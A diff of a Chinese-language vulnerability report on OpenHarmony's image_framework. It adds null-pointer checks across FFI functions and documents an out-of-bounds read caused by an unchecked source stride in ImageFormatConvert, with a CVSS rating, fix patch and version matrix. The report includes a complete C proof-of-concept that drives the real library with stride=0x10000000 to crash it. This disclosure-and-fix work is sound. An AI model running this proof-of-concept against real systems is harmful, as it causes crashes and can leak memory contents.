-    IMAGE_LOGE("[FfiOHOSCreateImageSourceByPath] errCode is nullptr");
-    return INIT_FAILED;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp
++++ b/foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp
+@@ -45,6 +45,10 @@
+ 
+ FFI_EXPORT int64_t FfiOHOSCreateImageSourceByPath(char* uri, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateImageSourceByPath] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByPath start");
+     std::string path = FileUrlToRawPath(uri);
+     std::unique_ptr<ImageSource> ptr_ = ImageSourceImpl::CreateImageSource(path, *errCode);
+@@ -77,6 +81,10 @@
+ 
+ FFI_EXPORT int64_t FfiOHOSCreateImageSourceByPathWithOption(char* uri, CSourceOptions opts, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateImageSourceByPathWithOption] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByPathWithOption start");
+     std::string path = FileUrlToRawPath(uri);
+     SourceOptions options = ParseCSourceOptions(opts);
+@@ -98,6 +106,10 @@
+ 
+ FFI_EXPORT int64_t FfiOHOSCreateImageSourceByFd(int fd, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateImageSourceByFd] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByFd start");
+     std::unique_ptr<ImageSource> ptr_ = ImageSourceImpl::CreateImageSource(fd, *errCode);
+     if (*errCode != SUCCESS_CODE) {
+@@ -117,6 +129,10 @@
+ 
+ FFI_EXPORT int64_t FfiOHOSCreateImageSourceByFdWithOption(int fd, CSourceOptions opts, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateImageSourceByFdWithOption] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByFdWithOption start");
+     SourceOptions options = ParseCSourceOptions(opts);
+     std::unique_ptr<ImageSource> ptr_ = ImageSourceImpl::CreateImageSourceWithOption(fd, options, *errCode);
+@@ -137,6 +153,10 @@
+ 
+ FFI_EXPORT int64_t FfiOHOSCreateImageSourceByBuffer(uint8_t* data, uint32_t size, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateImageSourceByBuffer] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByBuffer start");
+     std::unique_ptr<ImageSource> ptr_ = ImageSourceImpl::CreateImageSource(data, size, *errCode);
+     if (*errCode != SUCCESS_CODE) {
+@@ -157,6 +177,10 @@
+ FFI_EXPORT int64_t FfiOHOSCreateImageSourceByBufferWithOption(
+     uint8_t* data, uint32_t size, CSourceOptions opts, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateImageSourceByBufferWithOption] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByBufferWithOption start");
+     SourceOptions options = ParseCSourceOptions(opts);
+     std::unique_ptr<ImageSource> ptr_ = ImageSourceImpl::CreateImageSourceWithOption(data, size, options, *errCode);
+@@ -178,6 +202,10 @@
+ FFI_EXPORT int64_t FfiOHOSCreateImageSourceByRawFile(
+     int fd, int32_t offset, int32_t length, CSourceOptions opts, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateImageSourceByRawFile] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByRawFile start");
+     SourceOptions options = ParseCSourceOptions(opts);
+     std::unique_ptr<ImageSource> ptr_ = ImageSourceImpl::CreateImageSource(fd, offset, length, options, *errCode);
+@@ -198,6 +226,10 @@
+ FFI_EXPORT int64_t FfiOHOSCreateIncrementalSource(
+     const uint8_t* data, uint32_t size, CSourceOptions opts, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSCreateIncrementalSource] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSCreateIncrementalSource start");
+     SourceOptions options = ParseCSourceOptions(opts);
+     auto ptr = ImageSourceImpl::CreateIncrementalSource(data, size, options, *errCode);
+@@ -217,6 +249,10 @@
+ 
+ FFI_EXPORT CImageInfo FfiOHOSImageSourceGetImageInfo(int64_t id, uint32_t index, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSImageSourceGetImageInfo] errCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSImageSourceGetImageInfo start");
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+     CImageInfo ret = {};
+@@ -256,6 +292,10 @@
+ 
+ FFI_EXPORT CImageInfoV2 FfiOHOSImageSourceGetImageInfoV2(int64_t id, uint32_t index, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSImageSourceGetImageInfoV2] errCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSImageSourceGetImageInfoV2 start");
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+     CImageInfoV2 ret = {};
+@@ -309,6 +349,10 @@
+ 
+ FFI_EXPORT CArrString FfiOHOSGetSupportedFormats(int64_t id, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSGetSupportedFormats] errCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSGetSupportedFormats start");
+     CArrString ret = { .head = nullptr, .size = 0 };
+     *errCode = ERR_IMAGE_INIT_ABNORMAL;
+@@ -362,6 +406,10 @@
+ 
+ FFI_EXPORT char* FfiOHOSGetImageProperty(int64_t id, char* key, uint32_t index, char* defaultValue, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSGetImageProperty] errCode is nullptr");
++        return nullptr;
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSGetImageProperty start");
+     char* ret = nullptr;
+     *errCode = ERR_IMAGE_INIT_ABNORMAL;
+@@ -519,6 +567,10 @@
+ FFI_EXPORT CArrI64 FfiOHOSImageSourceCreatePixelMapList(
+     int64_t id, uint32_t index, CDecodingOptions opts, uint32_t* errorCode)
+ {
++    if (errorCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSImageSourceCreatePixelMapList] errorCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[ImageSource] CreatePixelMapList start");
+     CArrI64 ret = { .head = nullptr, .size = 0 };
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+@@ -561,6 +613,10 @@
+ FFI_EXPORT CArrI64 FfiOHOSImageSourceCreatePixelMapListV2(
+     int64_t id, uint32_t index, CDecodingOptionsV2 opts, uint32_t* errorCode)
+ {
++    if (errorCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSImageSourceCreatePixelMapListV2] errorCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSImageSourceCreatePixelMapListV2 start");
+     CArrI64 ret = { .head = nullptr, .size = 0 };
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+@@ -602,6 +658,10 @@
+ 
+ FFI_EXPORT CArrI32 FfiOHOSImageSourceGetDelayTime(int64_t id, uint32_t* errorCode)
+ {
++    if (errorCode == nullptr) {
++        IMAGE_LOGE("[FfiOHOSImageSourceGetDelayTime] errorCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[ImageSource] FfiOHOSImageSourceGetDelayTime start");
+     CArrI32 ret = { .head = nullptr, .size = 0 };
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+@@ -641,6 +701,10 @@
+ 
+ FFI_EXPORT CArrI32 FfiImageImageSourceImplGetDisposalTypeList(int64_t id, uint32_t* errorCode)
+ {
++    if (errorCode == nullptr) {
++        IMAGE_LOGE("[FfiImageImageSourceImplGetDisposalTypeList] errorCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[ImageSource] FfiImageImageSourceImplGetDisposalTypeList start");
+     CArrI32 ret = { .head = nullptr, .size = 0 };
+     auto instance = FFIData::GetData<ImageSourceImpl>(id);
+@@ -1493,6 +1557,10 @@
+ 
+ FFI_EXPORT int64_t FFiOHOSImageCreatorDequeueImage(int64_t id, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FFiOHOSImageCreatorDequeueImage] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("FFiOHOSImageCreatorDequeueImage start");
+     auto instance = FFIData::GetData<ImageCreatorImpl>(id);
+     if (!instance) {
+@@ -1569,6 +1637,10 @@
+ //  Picture
+ FFI_EXPORT int64_t FfiImagePictureImplCreatePicture(int64_t id, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiImagePictureImplCreatePicture] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[Picture] FfiImagePictureImplCreatePicture in");
+     auto pixelMapImpl = FFIData::GetData<PixelMapImpl>(id);
+     if (!pixelMapImpl) {
+@@ -1617,6 +1689,10 @@
+ 
+ FFI_EXPORT int64_t FfiImagePictureImplGetMetadata(int64_t id, int32_t metadataType, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiImagePictureImplGetMetadata] errCode is nullptr");
++        return INIT_FAILED;
++    }
+     IMAGE_LOGD("[Picture] FfiImagePictureImplGetMetadata in");
+     if (!Picture::IsValidPictureMetadataType(static_cast<MetadataType>(metadataType))) {
+         IMAGE_LOGE("Unsupport MetadataType");
+@@ -1697,6 +1773,10 @@
+ 
+ FFI_EXPORT CjProperties FfiImageMetadataImplGetAllProperties(int64_t id, uint32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        IMAGE_LOGE("[FfiImageMetadataImplGetAllProperties] errCode is nullptr");
++        return {};
++    }
+     IMAGE_LOGD("[Metadata] FfiImageMetadataImplGetAllProperties in");
+     CjProperties res = { 0 };
+     auto metadata = FFIData::GetData<MetadataImpl>(id);
+
 ```
 
 ---
-
 
 ## image-stride-oob-read
 
@@ -7380,91 +13137,263 @@ if (errCode == nullptr) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/image_framework（libimage_native.z.so；swscale 位于 libohosffmpeg.z.so） |
-| 源码文件 | frameworks/innerkitsimpl/converter/src/image_format_convert.cpp；image_format_convert_utils.cpp |
-| 关键行号 | `RGBConvert` L319-352（v7.0/master L336-338 `if (srcDataInfo.stride != 0) srcStride = srcDataInfo.stride;`）；`CheckConvertDataInfo` L415-439 无 stride 校验；`RGBToYuv` utils L1333-1362、`AlignBufferCore` L1215-1225（偶数宽高直接 return true）、`RGBToYuvParam` L134-145 写 `srcParam.stride[0]` |
-| CVE 编号 | （新发现；master 08b939bc 仍无修复） |
-| CWE 分类 | CWE-125（越界读） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:H` = 6.1） |
-| 评级依据 | 源 stride 未做下界及缓冲边界校验，被直接写入 swscale 的 `AVFrame::linesize[0]`；stride=0x10000000 时在 `libswscale/input.c:278` `rgb32ToY_c` 读源像素 SIGSEGV（真库 run_exit=139）；越界读内容会进入输出 YUV 缓冲，存在潜在信息泄露，定 Medium 6.1 |
+| 组件 | foundation/multimedia/image_framework |
+| 源码文件 | foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp:415-439（CheckConvertDataInfo 无 stride 校验） |
+| 关键行号 | [333, 350] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-125 |
 
-```cpp
-// image_format_convert.cpp（v7.0/master 修复前形态）
-uint32_t srcStride = 0;
-if (srcDataInfo.stride != 0) {
-    srcStride = srcDataInfo.stride;          // L336-338 未校验 stride 上/下界
-} else {
-    if (!CalcRGBStride(srcDataInfo.pixelFormat, srcDataInfo.imageSize.width, srcStride)) { ... }
+> 源码片段（`foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp:415-439（CheckConvertDataInfo 无 stride 校验）` 关键行号 [333, 350]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+{
+    return size.width > 0 && size.height > 0;
 }
-RGBDataInfo rgbDataInfo = {srcDataInfo.imageSize.width, srcDataInfo.imageSize.height, srcStride};
-if (!cvtFunc(srcDataInfo.buffer, rgbDataInfo, destInfo, srcDataInfo.colorSpace)) { ... }
+
+bool ImageFormatConvert::CheckConvertDataInfo(const ConvertDataInfo &convertDataInfo)
+{
+    if (convertDataInfo.buffer == nullptr) {
+        IMAGE_LOGE("buffer is null");
+        return false;
+    }
+
+    if (!IsSupport(convertDataInfo.pixelFormat)) {
+        IMAGE_LOGE("format is not support or invalid");
+        return false;
+    }
+
+    if (!IsValidSize(convertDataInfo.imageSize)) {
+        IMAGE_LOGE("image size is invalid");
+        return false;
+    }
+
+    size_t requiredSize = GetBufferSizeByFormat(convertDataInfo.pixelFormat, convertDataInfo.imageSize);
+    if (requiredSize == 0 || requiredSize > convertDataInfo.bufferSize) {
+        IMAGE_LOGE("buffer size is wrong");
+        return false;
+    }
+
+    return true;
+}
+
+size_t ImageFormatConvert::GetBufferSizeByFormat(PixelFormat format, const Size &size)
+{
+    size_t width = static_cast<size_t>(size.width);
+
 ```
 
 ### 2. 漏洞详细描述
 
-`ConvertImageFormat(const ConvertDataInfo&, DestConvertInfo&)` 在 `CheckConvertDataInfo`（L415-439）中只校验源 `buffer` 非空、源格式支持、`imageSize` 合法，以及 `GetBufferSizeByFormat(pixelFormat, imageSize) <= bufferSize`，**没有校验 `ConvertDataInfo::stride`**。v7.0/master 的 `RGBConvert` 在 `srcDataInfo.stride != 0` 时直接把它作为源行跨距（L336-338）构造 `RGBDataInfo`；`RGBToYuv` 的 `AlignSrcBuffer` 用 `stride / pixelBytes` 作为源宽度，宽高均为偶数时 `AlignBufferCore`（L1215-1225）直接返回 true（不复制也不检查缓冲区），随后 `RGBToYuvParam` 将 `rgbInfo.stride` 原样写入 `srcParam.stride[0]`，`SoftDecode` 写入 `AVFrame::linesize[0]` 交给 swscale。取 `stride=0x10000000` 时，swscale 读取第 1 行源像素即访问 `src+0x10000000` 未映射地址，在 `libswscale/input.c:278` `rgb16_32ToY_c_template`（`rgb32ToY_c`）SIGSEGV；越界读到的像素会经转换写入 `destInfo.buffer` 返回给调用方，具备潜在信息泄露面。反向/过小 stride 同样未被拒绝（可造成行重叠/后续越界），但本案以超大 stride 的确定性崩溃复现。v5.0/v5.1/v6.0 的 RGB 分支始终用 `CalcRGBStride(width)` 计算行跨距、忽略 `srcDataInfo.stride`，不受影响。
+CheckConvertDataInfo（image_format_convert.cpp:415-439）只检查源 buffer 非空、格式支持、imageSize 合法及 GetBufferSizeByFormat(pixelFormat, imageSize) <= bufferSize，未检查 ConvertDataInfo::stride。RGBConvert 在 srcDataInfo.stride != 0 时直接将其作为行跨距（L336-338），构造 RGBDataInfo{width,height,srcStride}；RGBToYuv（image_format_convert_utils.cpp:1333+）调用 AlignSrcBuffer(rgbInfo,...) 时按 stride/pixelBytes 计算宽度，宽高均为偶数时 AlignBufferCore（L1215-1225）直接返回 true 不做拷贝/校验；RGBToYuvParam 把 rgbInfo.stride 写入 srcParam.stride[0]，SoftDecode 写入 AVFrame::linesize[0] 后调用 sws_scale。超大 stride 使 swscale 读取源缓冲之外地址（libswscale/input.c:278 rgb16_32ToY_c_template）。反向/过小 stride 同样未被拒绝，可能造成行重叠或后续越界。v7.0 引入该 stride 覆盖逻辑；v5.0-6.0 始终由 CalcRGBStride 计算行跨距。
 
-**前置条件（如实说明）**：需要调用 `ConvertImageFormat` 并传入与 `imageSize`/`bufferSize` 不一致的 `stride`；正常 PixelMap/ImageSource 内部路径按宽度计算 stride，不触发。本条为转换库对调用方行跨距缺少边界校验的 CWE-125，需直接调用导出 API 构造输入。影响为越界读/崩溃及潜在输出侧信息泄露，按 Medium 6.1 计。
+**触发条件**：调用 ImageFormatConvert::ConvertImageFormat(src, dest)：src.buffer 为 64x64 RGBA_8888（16384 字节堆缓冲），src.bufferSize=16384，src.imageSize=64x64，src.pixelFormat=RGBA_8888(3)，src.colorSpace=SRGB(2)，src.stride=0x10000000；dest.width=64，dest.height=64，dest.format=NV12(9)，dest.allocType=0。对照：同一输入 stride=0 时返回 0，dest.bufferSize=6144。
 
-**上游状态**：v4.1 无 converter 文件；v5.0（b7622e00）、v5.1（3d19879d）、v6.0（bb307c2d）的 RGB 分支不用 `srcDataInfo.stride`，not_affected；v7.0（a495bcfa）与 master（08b939bc）均使用该字段且无边界校验，2026-12-16 复核 master 仍未见修复。
+**影响路径**：ImageFormatConvert::ConvertImageFormat(const ConvertDataInfo&, DestConvertInfo&)（L354）→ RGBConvert（L319-352，L336-338 使用 srcDataInfo.stride）→ RGBToYuv → SoftDecode
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/image_stride_oob_read/poc.c） */
-ConvertDataInfo info = { .buffer=src64x64RGBA, .bufferSize=16384,
-    .imageSize={64,64}, .pixelFormat=3 /*RGBA_8888*/, .colorSpace=2, .stride=0x10000000 };
-DestConvertInfo dest = { .width=64, .height=64, .format=9 /*NV12*/, .allocType=0 };
-ConvertImageFormat(info, dest);   /* swscale linesize=0x10000000 -> 越界读 SIGSEGV */
+/* Real-library client for ImageFormatConvert unvalidated RGB source stride
+ * (out-of-bounds read inside swscale).
+ *
+ * Target: real libimage_native.z.so
+ *   OHOS::Media::ImageFormatConvert::ConvertImageFormat(
+ *       const ConvertDataInfo& src, DestConvertInfo& dest)
+ *   src: PixelFormat::RGBA_8888 64x64 (bufferSize=16384), stride=0x10000000
+ *   dest: PixelFormat::NV12 64x64
+ *
+ * CheckConvertDataInfo validates only bufferSize >= width*height*4; it never
+ * validates srcDataInfo.stride.  RGBConvert stores stride into RGBDataInfo and
+ * RGBToYuvParam hands it straight to AVFrame::linesize[0].  Because width and
+ * height are even, AlignSrcBuffer() skips its alignment copy and swscale reads
+ * row 1 at src + 0x10000000 -> SIGSEGV.
+ *
+ *   ./client <lib> control  -> stride=0, conversion returns 0
+ *   ./client <lib> trigger  -> stride=0x10000000, OOB read
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+#include <vector>
+
+struct Size {
+    int32_t width;
+    int32_t height;
+};
+
+struct YUVDataInfo {
+    Size imageSize;
+    uint32_t yWidth;
+    uint32_t yHeight;
+    uint32_t uvWidth;
+    uint32_t uvHeight;
+    uint32_t yStride;
+    uint32_t uStride;
+    uint32_t vStride;
+    uint32_t uvStride;
+    uint32_t yOffset;
+    uint32_t uOffset;
+    uint32_t vOffset;
+    uint32_t uvOffset;
+};
+
+struct ConvertDataInfo {
+    uint8_t* buffer;
+    size_t bufferSize;
+    Size imageSize;
+    int32_t pixelFormat;
+    int32_t colorSpace;
+    YUVDataInfo yuvDataInfo;
+    uint32_t stride;
+};
+
+struct YUVConvertColorSpaceDetails {
+    uint8_t srcRange;
+    uint8_t dstRange;
+    int32_t srcYuvConversion;
+    int32_t dstYuvConversion;
+};
+
+struct DestConvertInfo {
+    uint32_t width;
+    uint32_t height;
+    int32_t format;
+    int32_t allocType;
+    uint8_t* buffer;
+    uint32_t bufferSize;
+    uint32_t yStride;
+    uint32_t uvStride;
+    uint32_t yOffset;
+    uint32_t uvOffset;
+    void* context;
+    YUVConvertColorSpaceDetails yuvConvertCSDetails;
+};
+
+using ConvertFn = uint32_t (*)(const ConvertDataInfo&, DestConvertInfo&);
+
+static const char* kSym =
+    "_ZN4OHOS5Media18ImageFormatConvert18ConvertImageFormatERKNS0_15ConvertDataInfoERNS0_15DestConvertInfoE";
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto fn = reinterpret_cast<ConvertFn>(dlsym(h, kSym));
+    if (fn == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    const uint32_t w = 64, hgt = 64;
+    std::vector<uint8_t> src(static_cast<size_t>(w) * hgt * 4, 0x40);
+    ConvertDataInfo info = {};
+    info.buffer = src.data();
+    info.bufferSize = src.size();
+    info.imageSize = { static_cast<int32_t>(w), static_cast<int32_t>(hgt) };
+    info.pixelFormat = 3;  /* PixelFormat::RGBA_8888 */
+    info.colorSpace = 2;   /* ColorSpace::SRGB */
+    info.stride = control ? 0u : 0x10000000u;
+
+    DestConvertInfo dest = {};
+    dest.width = w;
+    dest.height = hgt;
+    dest.format = 9;   /* PixelFormat::NV12 */
+    dest.allocType = 0;
+    fprintf(stderr, "[run] %s ConvertImageFormat src=64x64 RGBA_8888 stride=0x%x dest=64x64 NV12\n",
+        control ? "control" : "trigger", info.stride);
+    fflush(stderr);
+    uint32_t ret = fn(info, dest);
+    fprintf(stderr, "[run] returned %u dest.buffer=%p dest.bufferSize=%u\n", ret,
+        static_cast<void*>(dest.buffer), dest.bufferSize);
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/image_stride_oob_read/poc.c`；脚本 `tools/harness/repro/image_stride_oob_read/run.sh`。
-
-**运行结果（2026-12-16，真库 libimage_native.z.so）**：
-
-```
-trigger: [run] trigger ConvertImageFormat src=64x64 RGBA_8888 stride=0x10000000 dest=64x64 NV12
-         (SIGSEGV) trigger_exit=139
-         gdb: pc 0x7ffff4a84d95 -> libohosffmpeg.z.so file offset 0x644d95
-         llvm-addr2line(lib.unstripped)：rgb16_32ToY_c_template
-             third_party/ffmpeg/libswscale/input.c:278
-         反汇编 rgb32ToY_c 0x644d95: movl (%rsi,%rcx),%ecx
-control: [run] control ConvertImageFormat src=64x64 RGBA_8888 stride=0x0 dest=64x64 NV12
-         [run] returned 0 dest.bufferSize=6144，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/multimedia/image_framework/libimage_native.z.so`（swscale 位于依赖 `libohosffmpeg.z.so`），客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/image_stride_oob_read/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/image_stride_oob_read/run.sh      # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/image_stride_oob_read/run_gdb.sh  # gdb：libohosffmpeg 0x644d95 = input.c:278']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/image_framework` 的 `libimage_native.z.so`（ImageFormatConvert RGB→YUV 转换）。
-- **影响功能**：`ConvertImageFormat(ConvertDataInfo, DestConvertInfo)` 的 RGB 源→YUV 转换路径（RGBA_8888/BGRA_8888/RGB_888/RGB_565/RGBA_F16/RGBA_1010102 → NV12/NV21/P010 等）。
-- **影响版本**：v7.0（a495bcfa）、master（08b939bc）affected；v4.1 无 converter；v5.0/v5.1/v6.0 忽略调用方 stride → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（6.1）。未校验源 stride 导致 swscale 越界读与崩溃，并使越界源内容进入转换输出。
+**影响的代码模块**：foundation/multimedia/image_framework
+
+**影响的功能模块**：foundation/multimedia/image_framework · frameworks/innerkitsimpl/converter/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 08b939bce6fc 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 2 = 运行实证 1 + 符号探测 1；not_affected 4；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 `RGBConvert` 中先计算最小行字节数 `minStride`，对非零 `srcDataInfo.stride` 校验 `stride >= minStride` 且 `(uint64_t)stride * (height - 1) + minStride <= bufferSize`，不满足时释放 `CreateMemory` 分配并返回 `ERR_IMAGE_INVALID_PARAMETER`（补丁 `cases/image_stride_oob_read/patch.diff`，镜像 `patches/image_stride_oob_read.patch`）：
+在 RGBConvert 中对 srcDataInfo.stride 增加校验：先调用 CalcRGBStride 得到最小行字节数 minStride；若 srcDataInfo.stride != 0，则要求 stride >= minStride 且 (uint64_t)stride*(height-1)+minStride <= bufferSize，否则返回 ERR_IMAGE_INVALID_PARAMETER；缓冲不足时先释放 CreateMemory 分配。补丁见 cases/image_stride_oob_read/patch.diff（镜像 patches/image_stride_oob_read.patch）。
 
-```cpp
-uint32_t minStride = 0;
-if (!CalcRGBStride(srcDataInfo.pixelFormat, srcDataInfo.imageSize.width, minStride)) {
-    m->Release();
-    return ERR_IMAGE_INVALID_PARAMETER;
-}
-if (srcDataInfo.stride != 0) {
-    if (srcDataInfo.stride < minStride) { m->Release(); return ERR_IMAGE_INVALID_PARAMETER; }
-    uint64_t maxOffset = static_cast<uint64_t>(srcDataInfo.stride) *
-        static_cast<uint64_t>(srcDataInfo.imageSize.height - 1) + minStride;
-    if (maxOffset > srcDataInfo.bufferSize) { m->Release(); return ERR_IMAGE_INVALID_PARAMETER; }
-    srcStride = srcDataInfo.stride;
-} else {
-    srcStride = minStride;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp
++++ b/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp
+@@ -333,14 +333,28 @@
+     destInfo.buffer = reinterpret_cast<uint8_t *>(m->data.data);
+     destInfo.bufferSize = GetBufferSizeByFormat(destInfo.format, {destInfo.width, destInfo.height});
+     uint32_t srcStride = 0;
++    uint32_t minStride = 0;
++    if (!CalcRGBStride(srcDataInfo.pixelFormat, srcDataInfo.imageSize.width, minStride)) {
++        IMAGE_LOGE("RGBConvert CalcRGBStride failed");
++        m->Release();
++        return ERR_IMAGE_INVALID_PARAMETER;
++    }
+     if (srcDataInfo.stride != 0) {
+-        srcStride = srcDataInfo.stride;
+-    } else {
+-        if (!CalcRGBStride(srcDataInfo.pixelFormat, srcDataInfo.imageSize.width, srcStride)) {
+-            IMAGE_LOGE("RGBConvert CalcRGBStride failed");
++        if (srcDataInfo.stride < minStride) {
++            IMAGE_LOGE("RGBConvert stride is smaller than row size");
+             m->Release();
+             return ERR_IMAGE_INVALID_PARAMETER;
+         }
++        uint64_t maxOffset = static_cast<uint64_t>(srcDataInfo.stride) *
++            static_cast<uint64_t>(srcDataInfo.imageSize.height - 1) + minStride;
++        if (maxOffset > srcDataInfo.bufferSize) {
++            IMAGE_LOGE("RGBConvert stride goes past end of source buffer");
++            m->Release();
++            return ERR_IMAGE_INVALID_PARAMETER;
++        }
++        srcStride = srcDataInfo.stride;
++    } else {
++        srcStride = minStride;
+     }
+     RGBDataInfo rgbDataInfo = {srcDataInfo.imageSize.width, srcDataInfo.imageSize.height, srcStride};
+     if (!cvtFunc(srcDataInfo.buffer, rgbDataInfo, destInfo, srcDataInfo.colorSpace)) {
+
 ```
 
 ---
-
 
 ## udmf-cj-free-null
 
@@ -7472,91 +13401,218 @@ if (srcDataInfo.stride != 0) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/distributeddatamgr/udmf（CJ UDMF FFI 库 libcj_unified_data_channel_ffi.z.so） |
-| 源码文件 | interfaces/cj/src/unified_data_ffi.cpp；interfaces/cj/src/unified_record_ffi.cpp；interfaces/cj/src/utils.cpp |
-| 关键行号 | `FfiUDMFFreeDataProperties` unified_data_ffi.cpp:139-152（L141 `CParameters *p = properties->extras.head;`）；`FfiUDMFFreeCArrString` L154-157（L156 `Utils::FreeCArrString(*arrStr)` → utils.cpp:49）；`FfiUDMFFreeCjValueType` unified_record_ffi.cpp:288-299（L290 `if (val->string != nullptr)`）；`FfiUDMFFreeCRecord` L301-309（L303 `Utils::FreeCArrString(record->keys)`） |
-| CVE 编号 | （新发现；master 770f3433 已修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
